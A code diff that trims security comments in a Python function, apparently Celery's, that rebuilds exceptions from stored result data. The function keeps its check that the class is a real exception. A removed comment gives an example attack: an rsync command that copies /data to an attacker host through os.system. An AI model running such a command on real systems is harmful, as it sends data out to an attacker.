@@ -424,15 +424,8 @@ def exception_to_python(  # noqa: C901, PLR0912
 
     exc_msg = exc.exc_message
 
-    # If the recreated exception type isn't indeed an exception,
-    # this is a security issue. Without the condition below, an attacker
-    # could exploit a stored command vulnerability to execute arbitrary
-    # python code such as:
-    # The attacker sets the task's result to a failure in the result
-    # backend with the os as the module, the system function as the
-    # exception type and the payload
-    # rsync /data attacker@192.168.56.100:~/data
-    # as the exception arguments like so:
+    # The class comes from stored data: calling anything but an exception
+    # (os.system, eval) would let an attacker run code.
 
     if not isinstance(cls, type) or not issubclass(cls, BaseException):
         fake_exc_type = exc_type if exc_module is None else f"{exc_module}.{exc_type}"
@@ -443,9 +436,6 @@ def exception_to_python(  # noqa: C901, PLR0912
             ),
         )
 
-    # XXX: Without verifying `cls` is actually an exception class,
-    #      an attacker could execute arbitrary python code.
-    #      cls could be anything, even eval().
     exception: BaseException
     try:
         if exc.exc_kwargs is not None and issubclass(cls, Error):
